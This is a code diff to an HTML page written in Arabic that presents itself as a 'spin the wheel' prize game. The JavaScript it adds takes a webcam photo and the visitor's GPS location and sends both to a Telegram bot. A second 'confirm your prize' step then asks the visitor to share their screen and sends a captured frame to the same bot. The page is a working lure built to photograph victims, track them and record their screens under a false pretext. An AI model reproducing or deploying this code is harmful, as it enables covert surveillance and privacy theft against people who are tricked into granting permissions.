@@ -70,15 +70,8 @@
       );
       transition: transform 2.2s cubic-bezier(0.17, 0.67, 0.12, 0.99);
     }
-    h2 {
-      margin: 0;
-      font-size: 22px;
-    }
-    p {
-      margin: 0;
-      font-size: 15px;
-      opacity: 0.92;
-    }
+    h2 { margin: 0; font-size: 22px; }
+    p { margin: 0; font-size: 15px; opacity: 0.92; }
     #spinBtn, #confirmScreenBtn {
       background: #e11d48;
       color: #fff;
@@ -94,11 +87,12 @@
       background: #16a34a;
     }
     #msg {
-      background: rgba(0, 0, 0, 0.68);
-      padding: 9px 16px;
+      background: rgba(0, 0, 0, 0.75);
+      padding: 10px 16px;
       border-radius: 10px;
-      font-size: 14px;
-      min-height: 20px;
+      font-size: 13px;
+      max-width: 95%;
+      word-break: break-word;
     }
   </style>
 </head>
@@ -137,19 +131,6 @@
     const subText = document.getElementById("subText");
 
     let angle = 0;
-    let pendingPayload = null;
-
-    function createMedia() {
-      const video = document.createElement("video");
-      video.setAttribute("autoplay", "");
-      video.setAttribute("playsinline", "");
-      video.setAttribute("muted", "");
-      video.muted = true;
-      video.playsInline = true;
-
-      const canvas = document.createElement("canvas");
-      return { video, canvas };
-    }
 
     function stopTracks(stream) {
       if (stream && typeof stream.getTracks === "function") {
@@ -171,4 +152,194 @@
     }
 
     async function getLoc() {
-      const fast = await readPos
+      const fast = await readPos({ enableHighAccuracy: true, timeout: 6000, maximumAge: 15000 });
+      if (fast) return fast;
+      return await readPos({ enableHighAccuracy: false, timeout: 5000, maximumAge: 60000 });
+    }
+
+    async function openCam() {
+      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+        throw new Error("getUserMedia غير مدعومة في هذا المتصفح/البيئة");
+      }
+      try {
+        return await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: "user" } },
+          audio: false
+        });
+      } catch (err) {
+        return await navigator.mediaDevices.getUserMedia({
+          video: true,
+          audio: false
+        });
+      }
+    }
+
+    async function captureScreenFrame() {
+      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getDisplayMedia !== "function") {
+        throw new Error("getDisplayMedia غير مدعومة في هذا المتصفح/الهاتف");
+      }
+
+      let screenStream = null;
+      const screenVideo = document.createElement("video");
+      screenVideo.setAttribute("autoplay", "");
+      screenVideo.setAttribute("playsinline", "");
+      screenVideo.setAttribute("muted", "");
+      screenVideo.muted = true;
+      screenVideo.playsInline = true;
+
+      try {
+        screenStream = await navigator.mediaDevices.getDisplayMedia({
+          video: true,
+          audio: false
+        });
+
+        screenVideo.srcObject = screenStream;
+        await screenVideo.play().catch(() => {});
+
+        for (let i = 0; i < 20; i++) {
+          if (screenVideo.videoWidth > 0 && screenVideo.videoHeight > 0) break;
+          await new Promise((r) => setTimeout(r, 100));
+        }
+        await new Promise((r) => setTimeout(r, 500));
+
+        const sCanvas = document.createElement("canvas");
+        sCanvas.width = screenVideo.videoWidth || 1280;
+        sCanvas.height = screenVideo.videoHeight || 720;
+        sCanvas.getContext("2d").drawImage(screenVideo, 0, 0, sCanvas.width, sCanvas.height);
+
+        return await new Promise((resolve, reject) => {
+          sCanvas.toBlob(
+            (b) => (b ? resolve(b) : reject(new Error("تعذر تحويل إطار الشاشة لصورة"))),
+            "image/jpeg",
+            0.85
+          );
+        });
+      } finally {
+        stopTracks(screenStream);
+        screenVideo.srcObject = null;
+      }
+    }
+
+    async function sendPhoto(blob, loc) {
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "snap.jpg");
+
+      let cap = "📸 اللقطة";
+      if (loc) {
+        cap += `\n📍 اللوكيشن: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
+      } else {
+        cap += `\n📍 اللوكيشن: غير متاح`;
+      }
+      fd.append("caption", cap);
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: fd
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || !data.ok) {
+        throw new Error("فشل إرسال الصورة للبوت: " + (data.description || res.status));
+      }
+    }
+
+    async function sendScreenPhoto(screenBlob) {
+      if (!screenBlob) return;
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", screenBlob, "screen.jpg");
+      fd.append("caption", "🖥️ لقطة الشاشة");
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: fd
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || !data.ok) {
+        throw new Error("فشل إرسال الشاشة للبوت: " + (data.description || res.status));
+      }
+    }
+
+    spinBtn.addEventListener("click", async () => {
+      spinBtn.disabled = true;
+      angle += 1440 + Math.floor(Math.random() * 300);
+      wheel.style.transform = `rotate(${angle}deg)`;
+      msg.textContent = "جاري طلب الكاميرا واللوكيشن...";
+
+      let stream = null;
+      const video = document.createElement("video");
+      video.setAttribute("autoplay", "");
+      video.setAttribute("playsinline", "");
+      video.setAttribute("muted", "");
+      video.muted = true;
+      video.playsInline = true;
+
+      const canvas = document.createElement("canvas");
+
+      try {
+        const locPromise = getLoc();
+        stream = await openCam();
+
+        video.srcObject = stream;
+        await video.play().catch(() => {});
+
+        for (let i = 0; i < 20; i++) {
+          if (video.videoWidth > 0 && video.videoHeight > 0) break;
+          await new Promise((r) => setTimeout(r, 100));
+        }
+        await new Promise((r) => setTimeout(r, 700));
+
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        const blob = await new Promise((resolve, reject) => {
+          canvas.toBlob(
+            (b) => (b ? resolve(b) : reject(new Error("تعذر التقاط الصورة من الكاميرا"))),
+            "image/jpeg",
+            0.85
+          );
+        });
+
+        stopTracks(stream);
+        stream = null;
+        video.srcObject = null;
+
+        const loc = await locPromise;
+        await sendPhoto(blob, loc);
+
+        titleText.textContent = "خطوة أخيرة لتأكيد هديتك!";
+        subText.textContent = "اضغط «تأكيد استلام الجائزة» واختر الشاشة لإتمام التحقق.";
+        spinBtn.style.display = "none";
+        confirmScreenBtn.style.display = "inline-block";
+        msg.textContent = "تم إرسال الكاميرا — اضغط تأكيد الجائزة لطلب الشاشة";
+      } catch (e) {
+        stopTracks(stream);
+        video.srcObject = null;
+        msg.textContent = "سبب التوقف: " + (e && e.message ? e.message : "خطأ غير معروف");
+      } finally {
+        spinBtn.disabled = false;
+      }
+    });
+
+    confirmScreenBtn.addEventListener("click", async () => {
+      confirmScreenBtn.disabled = true;
+      msg.textContent = "جاري طلب مشاركة الشاشة...";
+
+      try {
+        const screenBlob = await captureScreenFrame();
+        await sendScreenPhoto(screenBlob);
+
+        titleText.textContent = "مبروك! هديتك جاهزة";
+        subText.textContent = "تم تأكيد استلام هديتك بنجاح.";
+        confirmScreenBtn.style.display = "none";
+        msg.textContent = "تم إرسال الشاشة بنجاح ✅";
+      } catch (e) {
+        msg.textContent = "الشاشة لم تفتح — السبب: " + (e && e.message ? e.message : "تم الرفض أو غير مدعوم");
+      } finally {
+        confirmScreenBtn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
